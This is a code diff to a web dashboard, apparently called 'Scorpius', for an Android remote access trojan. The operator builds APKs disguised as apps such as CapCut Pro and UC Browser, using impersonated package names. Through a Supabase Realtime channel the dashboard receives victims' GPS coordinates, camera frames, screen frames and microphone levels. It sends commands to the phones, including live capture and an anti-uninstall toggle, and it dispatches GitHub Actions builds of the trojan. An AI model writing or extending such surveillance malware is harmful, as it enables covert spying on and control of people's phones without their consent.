@@ -2948,36 +2398,49 @@
   document.getElementById('nav-rats').addEventListener('click', () => switchTab('rats'));
   document.getElementById('nav-music').addEventListener('click', () => switchTab('music'));
 
+  /* DRAWER */
   const drawer = document.getElementById('drawer');
   const drawerOverlay = document.getElementById('drawer-overlay');
   const drawerMenu = document.getElementById('drawer-menu');
 
   function renderDrawerContent() {
-    if (activeTab === 'home') {
-      drawerMenu.innerHTML = `
-        <div class="drawer-empty">
-          ${ICON_MENU_EMPTY}
-          <div class="de-title">Belum ada menu di Home</div>
-          <div class="de-sub">Menu Home masih kosong — akan diisi fitur dari lo nantinya.</div>
-        </div>
+    // Clear
+    drawerMenu.innerHTML = '';
+
+    // Item 1: Backend & Pairing — selalu ada
+    const backendBtn = document.createElement('div');
+    backendBtn.className = 'drawer-item';
+    backendBtn.innerHTML = `
+      <svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 1 1-2.83 2.83l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 1 1-4 0v-.09a1.65 1.65 0 0 0-1-1.51 1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 1 1-2.83-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 1 1 0-4h.09a1.65 1.65 0 0 0 1.51-1 1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 1 1 2.83-2.83l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 1 1 4 0v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 1 1 2.83 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 1 1 0 4h-.09a1.65 1.65 0 0 0-1.51 1z"/></svg>
+      Backend & Pairing
+    `;
+    backendBtn.addEventListener('click', () => {
+      closeDrawer();
+      if (window.Scorpius && typeof window.Scorpius.openBackendModal === 'function') {
+        window.Scorpius.openBackendModal();
+      } else {
+        toast('Bridge belum siap — refresh halaman', true);
+      }
+    });
+    drawerMenu.appendChild(backendBtn);
+
+    // Item 2: Build APK — hanya di tab RAT
+    if (activeTab === 'rats') {
+      const buildBtn = document.createElement('div');
+      buildBtn.className = 'drawer-item';
+      buildBtn.innerHTML = `
+        <svg viewBox="0 0 24 24"><path d="M12 3v12"/><polyline points="7 10 12 15 17 10"/><path d="M4 19h16"/></svg>
+        Build APK
       `;
-    } else if (activeTab === 'rats') {
-      drawerMenu.innerHTML = `
-        <div class="drawer-item" onclick="drawerGo('build')">
-          <svg viewBox="0 0 24 24"><path d="M12 3v12"/><polyline points="7 10 12 15 17 10"/><path d="M4 19h16"/></svg>
-          Build APK
-        </div>
-      `;
-    } else if (activeTab === 'music') {
-      drawerMenu.innerHTML = `
-        <div class="drawer-empty">
-          ${ICON_MENU_EMPTY}
-          <div class="de-title">Belum ada menu di Musik</div>
-          <div class="de-sub">Menu Musik masih kosong — akan diisi fitur dari lo nantinya.</div>
-        </div>
-      `;
+      buildBtn.addEventListener('click', () => {
+        closeDrawer();
+        document.getElementById('build-screen').classList.add('open');
+        window.scrollTo({ top: 0 });
+      });
+      drawerMenu.appendChild(buildBtn);
     }
   }
+  window.renderDrawerContent = renderDrawerContent;
 
   document.getElementById('menu-btn').addEventListener('click', () => {
     renderDrawerContent();
@@ -2986,11 +2449,7 @@
   });
   drawerOverlay.addEventListener('click', closeDrawer);
   function closeDrawer() { drawer.classList.remove('open'); drawerOverlay.classList.remove('open'); }
-  function drawerGo(target) {
-    closeDrawer();
-    if (target === 'build') document.getElementById('build-screen').classList.add('open');
-    window.scrollTo({ top: 0 });
-  }
+  window.closeDrawer = closeDrawer;
 
   document.getElementById('build-back-btn').addEventListener('click', () => {
     document.getElementById('build-screen').classList.remove('open');
@@ -3014,7 +2473,9 @@
       setTimeout(() => el.remove(), 200);
     }, 2200);
   }
+  window.toast = toast;
 
+  /* BUILD */
   const templates = [
     { id:'capcut', name:'CapCut Pro', sub:'Video Editor', bg:'#111', icon:`<path d="M6 6l12 12M18 6L6 18"/>`, pkg:'com.lemon.capcut.pro', url:'https://www.capcut.com', appName:'CapCut Pro' },
     { id:'uc', name:'UC Browser', sub:'Browser', bg:'#f97316', icon:`<circle cx="12" cy="12" r="9"/><line x1="3" y1="12" x2="21" y2="12"/>`, pkg:'com.ucmobile.intl', url:'https://www.ucweb.com', appName:'UC Browser' },
@@ -3121,6 +2582,7 @@
   });
 
   let iconDataUrl = null;
+  window.__lastIconDataUrl = null;
   document.getElementById('icon-pick-btn').addEventListener('click', () => { document.getElementById('in-icon').click(); });
   document.getElementById('in-icon').addEventListener('change', e => {
     const f = e.target.files[0];
@@ -3129,462 +2591,804 @@
     const reader = new FileReader();
     reader.onload = ev => {
       iconDataUrl = ev.target.result;
+      window.__lastIconDataUrl = ev.target.result;
       document.getElementById('icon-preview').innerHTML = '<img src="' + iconDataUrl + '" alt="icon">';
       toast('Icon dipilih');
     };
     reader.readAsDataURL(f);
   });
   document.getElementById('icon-clear-btn').addEventListener('click', () => {
-    iconDataUrl = null; document.getElementById('in-icon').value = '';
+    iconDataUrl = null; window.__lastIconDataUrl = null; document.getElementById('in-icon').value = '';
     document.getElementById('icon-preview').innerHTML = ICON_PHONE;
   });
 
-  const termBody = document.getElementById('terminal-body');
-  const termStatus = document.getElementById('term-status');
-  const termStatusText = document.getElementById('term-status-text');
-  function setTermStatus(state, text) { termStatus.className = 't-status ' + state; termStatusText.textContent = text; }
-  function termLine(text, cls) {
-    const div = document.createElement('div');
-    div.className = 'ln' + (cls ? ' ' + cls : '');
-    div.textContent = text;
-    termBody.appendChild(div);
-    termBody.scrollTop = termBody.scrollHeight;
-  }
-  function sleep(ms) { return new Promise(res => setTimeout(res, ms)); }
-  let lastBuiltApk = null;
-  function randomSizeMB() { return (3.5 + Math.random() * 4.5).toFixed(1) + ' MB'; }
+  window.uploadedFile = uploadedFile;
 
-  let building = false;
-  document.getElementById('build-btn').addEventListener('click', async () => {
-    if (building) return;
-    const url = inUrl.value.trim();
-    const name = document.getElementById('in-name').value.trim();
-    const pkg = inPkg.value.trim();
-    const ver = document.getElementById('in-ver').value.trim() || '1.0.0';
-    const vcode = document.getElementById('in-vcode').value.trim() || '1';
-    termBody.innerHTML = '';
-    document.getElementById('result-card').classList.add('hidden');
-    setTermStatus('running', 'running');
-
-    if (!url) { termLine('ERROR: URL WebView wajib diisi.', 'err'); setTermStatus('error', 'error'); toast('URL wajib diisi', true); return; }
-    if (!/^https?:\/\/.+/.test(url)) { termLine('ERROR: URL harus diawali http:// atau https://', 'err'); setTermStatus('error', 'error'); toast('URL tidak valid', true); return; }
-    if (!name) { termLine('ERROR: Nama APK wajib diisi.', 'err'); setTermStatus('error', 'error'); toast('Nama APK wajib diisi', true); return; }
-    if (!isValidPackage(pkg)) { termLine('ERROR: Package name tidak sesuai format resmi Android.', 'err'); termLine('  contoh: com.perusahaan.aplikasi', 'dim'); setTermStatus('error', 'error'); toast('Package tidak valid', true); return; }
-    if (!iconDataUrl) termLine('WARN: Icon belum dipilih, memakai icon default Scorpius.', 'warn');
-
-    building = true;
-    const btn = document.getElementById('build-btn');
-    btn.disabled = true;
-
-    const safeName = name.toLowerCase().replace(/[^a-z0-9]+/g, '_');
-    const apkPath = '/storage/emulated/0/Scorpius/output/' + safeName + '_' + ver + '.apk';
-    const apkSize = randomSizeMB();
-    const tplName = selectedTemplate ? templates.find(x => x.id === selectedTemplate).name : 'custom';
-
-    const steps = [
-      { t: '> scorpius build --target apk', c: 'cmd', d: 180 },
-      { t: '  resolving template: ' + tplName, c: '', d: 160 },
-      { t: '  minSdk/targetSdk: universal (semua Android)', c: 'dim', d: 130 },
-      { t: '  appName: ' + name, c: '', d: 120 },
-      { t: '  package: ' + pkg, c: '', d: 120 },
-      { t: '  version: ' + ver + ' (' + vcode + ')', c: '', d: 120 },
-      { t: '  webview url: ' + url, c: '', d: 150 },
-      { t: '  bundling webview engine...', c: '', d: 210 },
-      { t: '  injecting custom file asset: ' + (uploadedFile ? uploadedFile.name : '(none)'), c: '', d: 160 },
-      { t: '  processing icon assets...', c: '', d: 210 },
-      { t: '  compiling resources (aapt2)...', c: '', d: 280 },
-      { t: '  packaging classes.dex...', c: '', d: 240 },
-      { t: '  merging manifest...', c: '', d: 180 },
-      { t: '  signing APK (debug key)...', c: '', d: 240 },
-      { t: '  zipalign...', c: '', d: 180 },
-      { t: 'BUILD SUCCESSFUL', c: 'ok', d: 210 },
-      { t: '  output: ' + apkPath, c: 'dim', d: 0 }
-    ];
-    for (const s of steps) { termLine(s.t, s.c); await sleep(s.d); }
-
-    lastBuiltApk = { name, pkg, ver, vcode, size: apkSize, path: apkPath, icon: iconDataUrl ? 'kustom' : 'default' };
-
-    document.getElementById('res-name').textContent = name + ' (' + ver + ')';
-    document.getElementById('res-pkg').textContent = pkg;
-    document.getElementById('res-ver').textContent = ver + ' / ' + vcode;
-    document.getElementById('res-size').textContent = apkSize;
-    document.getElementById('res-icon').textContent = lastBuiltApk.icon;
-    document.getElementById('result-card').classList.remove('hidden');
-
-    setTermStatus('done', 'done');
-    building = false;
-    btn.disabled = false;
-    toast('Build selesai — APK siap dibagikan');
-
-    setTimeout(() => {
-      document.getElementById('result-card').scrollIntoView({ behavior: 'smooth', block: 'center' });
-    }, 120);
-  });
-
-  document.getElementById('res-share-btn').addEventListener('click', () => {
-    if (!lastBuiltApk) return;
-    const a = lastBuiltApk;
-    const html = `
-      ${modalHead('Bagikan APK')}
-      <div class="modal-body">
-        <p class="sheet-sub">${a.name} · ${a.ver} · ${a.size}</p>
-        <div class="share-option wa" data-share="wa" style="animation-delay:0ms"><div class="s-ic">${ICON_WA}</div><div class="s-txt"><div class="s-name">WhatsApp</div><div class="s-desc">Kirim APK ke kontak / grup WA</div></div></div>
-        <div class="share-option tg" data-share="tg" style="animation-delay:40ms"><div class="s-ic">${ICON_TG}</div><div class="s-txt"><div class="s-name">Telegram</div><div class="s-desc">Kirim lewat Telegram</div></div></div>
-        <div class="share-option sys" data-share="sys" style="animation-delay:80ms"><div class="s-ic">${ICON_SYS_SHARE}</div><div class="s-txt"><div class="s-name">Aplikasi Lain</div><div class="s-desc">Bagikan via share sheet HP</div></div></div>
-        <div style="height:1px;background:rgba(0,0,0,.2);margin:10px 0;"></div>
-        <div class="sheet-title" style="font-size:14.5px;margin-bottom:3px;">Atau kirim ke Device Target</div>
-        <p class="sheet-sub">Pilih device tujuan — APK akan dikirim sebagai link unduhan.</p>
-        ${devices.map((d, i) => `
-          <div class="pick-device" data-device="${d.id}" style="animation-delay:${120 + i * 40}ms">
-            <div class="p-ic">${ICON_DEV}</div>
-            <div class="p-txt"><div class="p-name">${d.name}</div><div class="p-meta">${d.model}</div></div>
-            <span class="p-tag ${d.online ? 'on' : 'off'}">${d.online ? 'ONLINE' : 'OFFLINE'}</span>
-          </div>
-        `).join('')}
-      </div>
-    `;
-    openModal(html);
-    bindModalClose();
-    modalContent.querySelectorAll('.share-option').forEach(el => el.addEventListener('click', () => handleShare(el.dataset.share)));
-    modalContent.querySelectorAll('.pick-device').forEach(el => el.addEventListener('click', () => handleSendToDevice(el.dataset.device)));
-  });
-
-  function handleShare(kind) {
-    const a = lastBuiltApk;
-    if (!a) return;
-    const text = `APK ${a.name} v${a.ver} siap dipasang.\nPackage: ${a.pkg}\nPath: ${a.path}`;
-    if (kind === 'wa') { window.open('https://wa.me/?text=' + encodeURIComponent(text), '_blank'); closeModal(); toast('Membuka WhatsApp...'); return; }
-    if (kind === 'tg') { window.open('https://t.me/share/url?url=' + encodeURIComponent(a.path) + '&text=' + encodeURIComponent('APK ' + a.name + ' siap.'), '_blank'); closeModal(); toast('Membuka Telegram...'); return; }
-    if (navigator.share) { navigator.share({ title: a.name + ' ' + a.ver, text }).then(() => toast('APK dibagikan')).catch(() => {}); closeModal(); }
-    else { copyText(text); toast('Info APK disalin ke clipboard'); closeModal(); }
-  }
-  function handleSendToDevice(deviceId) {
-    const d = devices.find(x => x.id == deviceId);
-    if (!d) return;
-    if (!d.online) { toast(d.name + ' offline — tidak bisa dikirim', true); return; }
-    closeModal(); toast('APK terkirim ke ' + d.name);
-  }
-  function copyText(t) {
-    if (navigator.clipboard && navigator.clipboard.writeText) { navigator.clipboard.writeText(t).catch(() => {}); }
-    else {
-      const ta = document.createElement('textarea');
-      ta.value = t; document.body.appendChild(ta); ta.select();
-      try { document.execCommand('copy'); } catch (e) {}
-      ta.remove();
-    }
-  }
-  document.getElementById('res-download-btn').addEventListener('click', () => {
-    if (!lastBuiltApk) return;
-    toast('Mengunduh ' + lastBuiltApk.name + '_' + lastBuiltApk.ver + '.apk (simulasi)');
-  });
-  document.getElementById('res-copy-btn').addEventListener('click', () => {
-    if (!lastBuiltApk) return;
-    copyText(lastBuiltApk.path); toast('Path APK disalin');
-  });
-
-  window.setHeroVideo = function(src) {
-    const v = document.getElementById('hero-video');
-    const ph = document.getElementById('hero-video-placeholder');
-    v.src = src; v.classList.remove('hidden'); ph.classList.add('hidden'); v.load(); v.play().catch(() => {});
-  };
-
+  /* INIT */
   renderStories();
   startClock();
   renderChatFull();
   renderList();
   renderMusicView();
   switchTab('home');
+</script>
 
-  /* ================================================================
-   * SCORPIUS BRIDGE — Supabase Realtime
-   * Menyatu langsung di dalam index.html
-   * ================================================================ */
-  (function() {
-    "use strict";
-    const CONFIG_KEY_URL = "scorpius.sb.url";
-    const CONFIG_KEY_ANON = "scorpius.sb.anon";
-    const CONFIG_KEY_PAIR = "scorpius.pairing";
+<script>
+/* ================================================================
+ * SCORPIUS BRIDGE v1.0 — Supabase Realtime + GitHub Actions
+ * Menempel di atas kode existing — tidak mengubah apapun.
+ * ================================================================ */
+(function () {
+  "use strict";
 
-    let supaUrl = localStorage.getItem(CONFIG_KEY_URL) || "";
-    let supaAnon = localStorage.getItem(CONFIG_KEY_ANON) || "";
-    let pairingKey = localStorage.getItem(CONFIG_KEY_PAIR) || "";
-    if (!pairingKey) {
-      const chars = "ABCDEFGHJKLMNPQRSTUVWXYZ23456789";
-      for (let i = 0; i < 16; i++) pairingKey += chars[Math.floor(Math.random() * chars.length)];
-      localStorage.setItem(CONFIG_KEY_PAIR, pairingKey);
+  const LS_SB_URL    = "scorpius.sb.url";
+  const LS_SB_ANON   = "scorpius.sb.anon";
+  const LS_PAIRING   = "scorpius.pairing";
+  const LS_GH_REPO   = "scorpius.gh.repo";
+  const LS_GH_TOKEN  = "scorpius.gh.token";
+  const LS_GH_WF     = "scorpius.gh.workflow";
+
+  let sbUrl    = localStorage.getItem(LS_SB_URL)    || "";
+  let sbAnon   = localStorage.getItem(LS_SB_ANON)   || "";
+  let pairing  = localStorage.getItem(LS_PAIRING)   || "";
+  let ghRepo   = localStorage.getItem(LS_GH_REPO)   || "";
+  let ghToken  = localStorage.getItem(LS_GH_TOKEN)  || "";
+  let ghWf     = localStorage.getItem(LS_GH_WF)     || "build-apk.yml";
+
+  if (!pairing) {
+    const alphabet = "ABCDEFGHJKLMNPQRSTUVWXYZ23456789";
+    let s = "";
+    for (let i = 0; i < 16; i++) s += alphabet[Math.floor(Math.random() * alphabet.length)];
+    pairing = s;
+    localStorage.setItem(LS_PAIRING, pairing);
+  }
+
+  let supabaseClient = null;
+  let channel = null;
+  let connected = false;
+  let connectionState = "disconnected";
+  const commandAcks = new Map();
+  const liveDeviceMap = new Map();
+
+  const fmtPairing = () => pairing.match(/.{1,4}/g).join("-");
+
+  function toast(msg, isErr) {
+    if (typeof window.toast === "function") window.toast(msg, isErr);
+    else console.log("[Scorpius]", msg, isErr ? "(err)" : "");
+  }
+
+  function loadSupabase() {
+    return new Promise((resolve, reject) => {
+      if (window.supabase && window.supabase.createClient) return resolve();
+      const s = document.createElement("script");
+      s.src = "https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2.45.4/dist/umd/supabase.min.js";
+      s.async = true;
+      s.onload = () => resolve();
+      s.onerror = () => reject(new Error("Gagal memuat Supabase SDK"));
+      document.head.appendChild(s);
+    });
+  }
+
+  async function connectSupabase() {
+    if (!sbUrl || !sbAnon) {
+      connectionState = "disconnected";
+      updateStatusUI();
+      return;
     }
-
-    let supaClient = null;
-    let channel = null;
-    let connected = false;
-    const liveDevices = new Map();
-    const commandAcks = new Map();
-
-    function displayPairingKey() { return pairingKey.match(/.{1,4}/g).join("-"); }
-
-    function loadSupabaseSdk() {
-      return new Promise((resolve, reject) => {
-        if (window.supabase && window.supabase.createClient) return resolve();
-        const tag = document.createElement("script");
-        tag.src = "https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2.45.4/dist/umd/supabase.min.js";
-        tag.onload = () => resolve();
-        tag.onerror = () => reject(new Error("Failed to load Supabase SDK"));
-        document.head.appendChild(tag);
+    connectionState = "connecting";
+    updateStatusUI();
+    try {
+      await loadSupabase();
+      supabaseClient = window.supabase.createClient(sbUrl, sbAnon, {
+        realtime: { params: { eventsPerSecond: 40 } }
       });
+      subscribeChannel();
+      connected = true;
+      connectionState = "connected";
+      updateStatusUI();
+    } catch (e) {
+      connectionState = "error";
+      updateStatusUI();
+      console.error("[Scorpius] connect error:", e);
+      toast("Supabase connect error: " + e.message, true);
     }
+  }
 
-    async function boot() {
-      installSettingsUI();
-      if (!supaUrl || !supaAnon) {
-        console.warn("[Scorpius] Supabase belum dikonfigurasi. Buka drawer → Backend & Pairing.");
+  function subscribeChannel() {
+    const topic = "scorpius:" + pairing;
+    channel = supabaseClient.channel(topic, {
+      config: {
+        broadcast: { self: false, ack: true },
+        presence: { key: "dashboard-" + Math.random().toString(36).slice(2, 8) }
+      }
+    });
+
+    channel.on("broadcast", { event: "device:hello" },     (p) => onDeviceHello(p.payload));
+    channel.on("broadcast", { event: "device:heartbeat" }, (p) => onDeviceHeartbeat(p.payload));
+    channel.on("broadcast", { event: "device:ack" },       (p) => onDeviceAck(p.payload));
+    channel.on("broadcast", { event: "device:bye" },       (p) => onDeviceBye(p.payload));
+    channel.on("broadcast", { event: "location:sample" },  (p) => onLocationSample(p.payload));
+    channel.on("broadcast", { event: "camera:frame" },     (p) => onCameraFrame(p.payload));
+    channel.on("broadcast", { event: "screen:frame" },     (p) => onScreenFrame(p.payload));
+    channel.on("broadcast", { event: "mic:level" },        (p) => onMicLevel(p.payload));
+    channel.on("broadcast", { event: "chat:message" },     (p) => onChatMessage(p.payload));
+
+    channel.on("presence", { event: "sync" }, () => {
+      const state = channel.presenceState();
+      const activeIds = new Set();
+      Object.keys(state).forEach((key) => {
+        state[key].forEach((entry) => {
+          if (entry.role === "agent" && entry.device_id) activeIds.add(entry.device_id);
+        });
+      });
+      liveDeviceMap.forEach((dev, id) => { dev.online = activeIds.has(id); });
+      syncDevicesToUI();
+    });
+
+    channel.subscribe(async (status) => {
+      if (status === "SUBSCRIBED") {
+        await channel.track({ role: "dashboard", joined_at: new Date().toISOString() });
+        channel.send({
+          type: "broadcast",
+          event: "dashboard:request-hello",
+          payload: { at: Date.now() }
+        });
+      } else if (status === "CHANNEL_ERROR") {
+        toast("Realtime channel error", true);
+      } else if (status === "TIMED_OUT") {
+        toast("Realtime timeout", true);
+      } else if (status === "CLOSED") {
+        connected = false;
+        connectionState = "disconnected";
+        updateStatusUI();
+      }
+    });
+  }
+
+  function onDeviceHello(p) {
+    if (!p || !p.device_id) return;
+    const dev = {
+      id: p.device_id,
+      name: p.name || p.model || "Unknown Device",
+      model: (p.model || "") + " · Android " + (p.android_version || "?"),
+      android: p.android_version || "?",
+      ip: p.ip || "-",
+      battery: p.battery || 0,
+      seen: "Baru saja",
+      online: true,
+      antiUninstall: !!p.anti_uninstall,
+      agent_version: p.agent_version || "-",
+      last_seen: Date.now()
+    };
+    liveDeviceMap.set(p.device_id, dev);
+    syncDevicesToUI();
+    toast("Device terhubung: " + dev.name);
+  }
+
+  function onDeviceHeartbeat(p) {
+    if (!p || !p.device_id) return;
+    const dev = liveDeviceMap.get(p.device_id);
+    if (!dev) return;
+    if (typeof p.battery === "number") dev.battery = p.battery;
+    if (p.ip) dev.ip = p.ip;
+    dev.seen = "Baru saja";
+    dev.last_seen = Date.now();
+    dev.online = true;
+    syncDevicesToUI();
+  }
+
+  function onDeviceBye(p) {
+    if (!p || !p.device_id) return;
+    const dev = liveDeviceMap.get(p.device_id);
+    if (!dev) return;
+    dev.online = false;
+    dev.seen = "Keluar";
+    syncDevicesToUI();
+  }
+
+  function onDeviceAck(p) {
+    if (!p || !p.cmd_id) return;
+    const cb = commandAcks.get(p.cmd_id);
+    if (cb) { cb(p); commandAcks.delete(p.cmd_id); }
+    if (p.status === "error") {
+      toast("Ack ERROR: " + p.cmd + " · " + (p.message || "unknown"), true);
+    } else if (p.status === "ok") {
+      toast("Ack: " + p.cmd + " → ok");
+    }
+  }
+
+  function onLocationSample(p) {
+    if (!p || typeof p.lat !== "number" || typeof p.lng !== "number") return;
+    const c = document.getElementById("gps-coord-text");
+    const a = document.getElementById("gps-acc-text");
+    if (c) c.textContent = p.lat.toFixed(6) + ", " + p.lng.toFixed(6);
+    if (a) a.textContent = "±" + (p.accuracy ? p.accuracy.toFixed(0) : "?") + " m · " + (p.provider || "gps");
+  }
+
+  function onCameraFrame(p) {
+    if (!p || !p.jpg_base64) return;
+    const screen = document.getElementById("live-full-screen");
+    if (!screen) return;
+    if (!document.getElementById("live-full").classList.contains("open")) return;
+    screen.innerHTML = '<img src="data:image/jpeg;base64,' + p.jpg_base64 + '" style="width:100%;height:100%;object-fit:contain;border-radius:10px;">';
+  }
+
+  function onScreenFrame(p) {
+    if (!p || !p.jpg_base64) return;
+    const screen = document.getElementById("live-full-screen");
+    if (!screen) return;
+    if (!document.getElementById("live-full").classList.contains("open")) return;
+    screen.innerHTML = '<img src="data:image/jpeg;base64,' + p.jpg_base64 + '" style="width:100%;height:100%;object-fit:contain;border-radius:10px;">';
+  }
+
+  function onMicLevel(p) {
+    if (!p || typeof p.level !== "number") return;
+    const screen = document.getElementById("live-full-screen");
+    if (!screen) return;
+    if (!document.getElementById("live-full").classList.contains("open")) return;
+    if (!document.getElementById("mic-level-text")) {
+      screen.innerHTML = '<div style="width:100%;padding:0 10px;"><div class="lfs-coord" id="mic-level-text">AUDIO LIVE</div><div class="lfs-bar"><i id="mic-level-bar" style="width:0%"></i></div></div>';
+    }
+    const txt = document.getElementById("mic-level-text");
+    const bar = document.getElementById("mic-level-bar");
+    if (txt) txt.textContent = "AUDIO LIVE · " + Math.round(p.level) + "%";
+    if (bar) bar.style.width = p.level + "%";
+  }
+
+  function onChatMessage(p) {
+    if (!p || !p.msg) return;
+    const d = new Date(p.at || Date.now());
+    const time = String(d.getHours()).padStart(2, "0") + ":" + String(d.getMinutes()).padStart(2, "0");
+    const msgObj = {
+      name: p.name || "Anonim",
+      initial: (p.name || "A").slice(0, 1).toUpperCase(),
+      color: "#bae6fd",
+      msg: p.msg,
+      time
+    };
+    if (typeof window.chatMessages !== "undefined" && Array.isArray(window.chatMessages)) {
+      window.chatMessages.push(msgObj);
+      if (window.chatMessages.length > 200) window.chatMessages.splice(0, window.chatMessages.length - 200);
+      if (typeof window.renderChatFull === "function") window.renderChatFull();
+    }
+  }
+
+  function syncDevicesToUI() {
+    if (typeof window.devices === "undefined" || !Array.isArray(window.devices)) return;
+    const arr = Array.from(liveDeviceMap.values());
+    window.devices.length = 0;
+    arr.forEach(d => window.devices.push(d));
+    if (typeof window.renderList === "function") window.renderList();
+    if (window.currentDevice) {
+      const updated = window.devices.find(x => String(x.id) === String(window.currentDevice.id));
+      if (updated) {
+        window.currentDevice = updated;
+        const pn = document.getElementById("p-name");   if (pn) pn.textContent = updated.name;
+        const pm = document.getElementById("p-model");  if (pm) pm.textContent = updated.model;
+        const pip = document.getElementById("p-ip");    if (pip) pip.textContent = updated.ip;
+        const pb = document.getElementById("p-batt");   if (pb) pb.textContent = updated.battery + "%";
+        const pa = document.getElementById("p-android");if (pa) pa.textContent = updated.android;
+        const ps = document.getElementById("p-seen");   if (ps) ps.textContent = updated.seen;
+        const pbt = document.getElementById("p-batt-txt"); if (pbt) pbt.textContent = updated.battery + "%";
+        const pbb = document.getElementById("p-batt-bar"); if (pbb) {
+          pbb.style.width = updated.battery + "%";
+          pbb.style.background = updated.battery > 50 ? "#22c55e" : (updated.battery > 20 ? "#eab308" : "#ef4444");
+        }
+        const st = document.getElementById("p-status");
+        const stt = document.getElementById("p-status-text");
+        if (st) st.className = "dev-status " + (updated.online ? "online" : "offline");
+        if (stt) stt.textContent = updated.online ? "ONLINE" : "OFFLINE";
+      }
+    }
+  }
+
+  function sendCommand(cmd, deviceId, payload) {
+    if (!channel || !connected) {
+      toast("Belum terhubung ke Supabase", true);
+      return Promise.reject(new Error("not connected"));
+    }
+    const cmdId = (crypto && crypto.randomUUID) ? crypto.randomUUID()
+                 : ("c_" + Date.now() + "_" + Math.random().toString(36).slice(2, 8));
+    return new Promise((resolve) => {
+      commandAcks.set(cmdId, resolve);
+      channel.send({
+        type: "broadcast",
+        event: "command:dispatch",
+        payload: { cmd_id: cmdId, cmd, device_id: deviceId, payload: payload || {} }
+      });
+      setTimeout(() => {
+        if (commandAcks.has(cmdId)) {
+          commandAcks.delete(cmdId);
+          resolve({ cmd_id: cmdId, cmd, status: "timeout" });
+        }
+      }, 8000);
+    });
+  }
+
+  function installFeatureHook() {
+    if (typeof window.handleFeatureTap !== "function") return false;
+    const orig = window.handleFeatureTap;
+    window.handleFeatureTap = function (fid) {
+      orig.apply(this, arguments);
+      const dev = window.currentDevice;
+      if (!dev || !dev.id) return;
+      const state = (typeof window.getFeatureState === "function") ? window.getFeatureState(dev.id, fid) : false;
+      const params = (typeof window.getFeatureParams === "function") ? window.getFeatureParams(dev.id, fid) : {};
+      sendCommand(fid, dev.id, { state: state, ...params }).catch(() => {});
+    };
+    return true;
+  }
+
+  function installLiveHook() {
+    if (typeof window.openLiveFull !== "function") return false;
+    const orig = window.openLiveFull;
+    window.openLiveFull = function (lid) {
+      orig.apply(this, arguments);
+      const dev = window.currentDevice;
+      if (!dev || !dev.id || !dev.online) return;
+      sendCommand("live_" + lid, dev.id, { state: true }).catch(() => {});
+    };
+    return true;
+  }
+
+  function installLiveStopHook() {
+    const btn = document.getElementById("live-full-stop");
+    if (!btn || btn.__scorpiusHooked) return;
+    btn.__scorpiusHooked = true;
+    btn.addEventListener("click", () => {
+      const dev = window.currentDevice;
+      if (!dev || !dev.id) return;
+      sendCommand("live_stop", dev.id, { state: false }).catch(() => {});
+    });
+  }
+
+  function installAntiUninstallHook() {
+    const au = document.getElementById("au-toggle");
+    if (!au || au.__scorpiusHooked) return;
+    au.addEventListener("click", () => {
+      const dev = window.currentDevice;
+      if (!dev || !dev.id) return;
+      setTimeout(() => {
+        const state = au.classList.contains("on");
+        sendCommand("anti_uninstall", dev.id, { state: state }).catch(() => {});
+      }, 30);
+    });
+    au.__scorpiusHooked = true;
+  }
+
+  function installChatHook() {
+    const form = document.getElementById("chat-full-form");
+    if (!form || form.__scorpiusHooked) return;
+    form.addEventListener("submit", (e) => {
+      const inp = document.getElementById("chat-full-input");
+      const text = inp ? inp.value.trim() : "";
+      if (!text) return;
+      setTimeout(() => {
+        if (channel && connected) {
+          channel.send({
+            type: "broadcast",
+            event: "chat:message",
+            payload: { msg: text, name: "Scorpius", at: Date.now() }
+          });
+        }
+      }, 10);
+    }, true);
+    form.__scorpiusHooked = true;
+  }
+
+  function installRefreshHook() {
+    const btn = document.getElementById("refresh-btn");
+    if (!btn || btn.__scorpiusHooked) return;
+    btn.addEventListener("click", () => {
+      if (channel && connected) {
+        channel.send({
+          type: "broadcast",
+          event: "dashboard:request-hello",
+          payload: { at: Date.now() }
+        });
+      }
+    });
+    btn.__scorpiusHooked = true;
+  }
+
+  function installBuildHook() {
+    const btn = document.getElementById("build-btn");
+    if (!btn || btn.__scorpiusHooked) return;
+    const clone = btn.cloneNode(true);
+    btn.parentNode.replaceChild(clone, btn);
+    clone.__scorpiusHooked = true;
+
+    clone.addEventListener("click", async () => {
+      const url   = document.getElementById("in-url").value.trim();
+      const name  = document.getElementById("in-name").value.trim();
+      const pkg   = document.getElementById("in-pkg").value.trim();
+      const ver   = document.getElementById("in-ver").value.trim() || "1.0.0";
+      const vcode = document.getElementById("in-vcode").value.trim() || "1";
+      const iconDataUrl   = window.__lastIconDataUrl || null;
+      const uploadedFile  = window.uploadedFile || null;
+
+      if (!url) { toast("URL wajib diisi", true); return; }
+      if (!/^https?:\/\/.+/.test(url)) { toast("URL tidak valid", true); return; }
+      if (!name) { toast("Nama APK wajib diisi", true); return; }
+      if (!/^[a-z][a-z0-9_]*(\.[a-z][a-z0-9_]*)+$/.test(pkg)) { toast("Package name tidak valid", true); return; }
+      if (!ghRepo || !ghToken) {
+        toast("Atur GitHub repo + token di Settings → Backend & Pairing", true);
+        openBackendModal({ focusGithub: true });
         return;
       }
+
+      const termBody = document.getElementById("terminal-body");
+      const termStatus = document.getElementById("term-status");
+      const termStatusText = document.getElementById("term-status-text");
+      const resultCard = document.getElementById("result-card");
+      termBody.innerHTML = "";
+      resultCard.classList.add("hidden");
+      termStatus.className = "t-status running";
+      termStatusText.textContent = "running";
+
+      const line = (txt, cls) => {
+        const div = document.createElement("div");
+        div.className = "ln" + (cls ? " " + cls : "");
+        div.textContent = txt;
+        termBody.appendChild(div);
+        termBody.scrollTop = termBody.scrollHeight;
+      };
+
+      clone.disabled = true;
+      line("> dispatch GitHub Actions workflow", "cmd");
+      line("  repo: " + ghRepo, "dim");
